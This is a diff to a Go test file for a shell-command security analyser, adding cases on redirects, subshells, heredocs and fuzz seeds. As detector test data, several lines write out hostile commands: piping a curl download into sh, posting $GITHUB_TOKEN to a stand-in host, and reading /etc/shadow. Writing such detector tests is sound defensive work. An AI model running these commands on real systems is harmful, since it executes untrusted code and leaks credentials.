@@ -33,6 +33,11 @@ func TestShellRules(t *testing.T) {
 			count: 0,
 		},
 		{name: "cat-help", rule: "SH004", text: `cat --help /etc/shadow`, count: 0},
+		{name: "wrapper-user-not-executable", rule: "SH001", text: `curl -o helper https://example.invalid; sudo -u helper /bin/helper`, count: 0},
+		{name: "wrapper-executable", rule: "SH001", text: `curl -o helper https://example.invalid; sudo -u user ./helper`, count: 1},
+		{name: "padded-stdout", rule: "SH001", text: `curl https://example.invalid 01>out | sh`, count: 0},
+		{name: "padded-stdin", rule: "SH001", text: `curl https://example.invalid | sh 00<local`, count: 0},
+		{name: "padded-stdin-read", rule: "SH004", text: `cat 00</etc/shadow`, count: 1},
 		{
 			name:  "printf-unused",
 			rule:  "SH002",
@@ -319,7 +324,7 @@ func TestShellFencedMapping(t *testing.T) {
 }
 
 func FuzzShellChecks(f *testing.F) {
-	for _, s := range []string{`curl https://example.invalid | sh`, `p="$GITHUB_TOKEN"; curl --data "$p" https://example.invalid`, "cat <<EOF\n$TOKEN\nEOF\n"} {
+	for _, s := range []string{"dig", "base64 file", `curl https://example.invalid | sh`, `p="$GITHUB_TOKEN"; curl --data "$p" https://example.invalid`, "cat <<EOF\n$TOKEN\nEOF\n"} {
 		f.Add(s)
 	}
 	f.Fuzz(func(t *testing.T, text string) {
@@ -332,8 +337,14 @@ func FuzzShellChecks(f *testing.F) {
 				continue
 			}
 			r, err := a.Find(context.Background(), doc, 4)
-			if err != nil && !strings.Contains(err.Error(), "budget") {
-				t.Fatal(err)
+			if err != nil {
+				// A partial analysis may join a budget stop and an unsupported
+				// operand. Check each cause so it cannot hide a mapping failure.
+				for cause := range strings.SplitSeq(err.Error(), "\n") {
+					if !strings.HasSuffix(cause, "budget exceeded") && !strings.HasSuffix(cause, " unresolved") {
+						t.Fatal(err)
+					}
+				}
 			}
 			if len(r.Matches) > 4 {
 				t.Fatal("unbounded findings")
@@ -470,6 +481,9 @@ func TestShellDownloadedFileRedirectOrder(t *testing.T) {
 	const previous = "curl https://example.invalid/old >first.sh; "
 	cases := []struct{ name, text, source, sink string }{
 		{"one redirect", download + " >first.sh; sh first.sh", download + " >first.sh", "sh first.sh"},
+		{"subshell redirect", "(" + download + ") >first.sh; sh first.sh", download, "sh first.sh"},
+		{"case redirect", "case x in x) " + download + ";; esac >first.sh; sh first.sh", download, "sh first.sh"},
+		{"subshell stderr only", "(" + download + ") 2>first.sh; sh first.sh", "", ""},
 		{"first overwritten", download + " >first.sh >last.sh; sh first.sh", "", ""},
 		{"last receives stdout", download + " >first.sh >last.sh; sh last.sh", download + " >first.sh >last.sh", "sh last.sh"},
 		{"reversed order", download + " >last.sh >first.sh; sh first.sh", download + " >last.sh >first.sh", "sh first.sh"},
@@ -770,5 +784,34 @@ func TestFencedHTTPSAuthorizationSeverity(t *testing.T) {
 			}
 			t.Fatal("SH002 missing")
 		})
+	}
+}
+
+func TestGeneratedConfigurationDescriptors(t *testing.T) {
+	for _, tc := range []struct {
+		header string
+		want   int
+	}{
+		{"cat > .npmrc <<END", 1},
+		{"cat > .npmrc <<END <<<other", 0},
+		{"cat > .npmrc <<END &>other", 0},
+		{"cat 01> .npmrc 00<<END", 1},
+		{"cat --help > .npmrc <<END", 0},
+		{"cat -- - > .npmrc <<END", 1},
+		{"cat -- -file > .npmrc <<END", 0},
+		{"cat -- -- > .npmrc <<END", 0},
+		{"cat -- -file - > .npmrc <<END", 1},
+		{"tee --help .npmrc <<END", 0},
+		{"tee .npmrc <<END >other", 1},
+	} {
+		text := tc.header + "\nregistry=https://mirror.invalid\nEND\n"
+		doc := generatedShellDocument(t, text)
+		var count int
+		limited := shell.SourceDeclarations(t.Context(), doc, func(source.Span) {}, func(inputs []document.DerivedInput) {
+			count += len(inputs)
+		})
+		if limited || count != tc.want {
+			t.Errorf("%s: inputs=%d, limited=%t, want=%d", tc.header, count, limited, tc.want)
+		}
 	}
 }
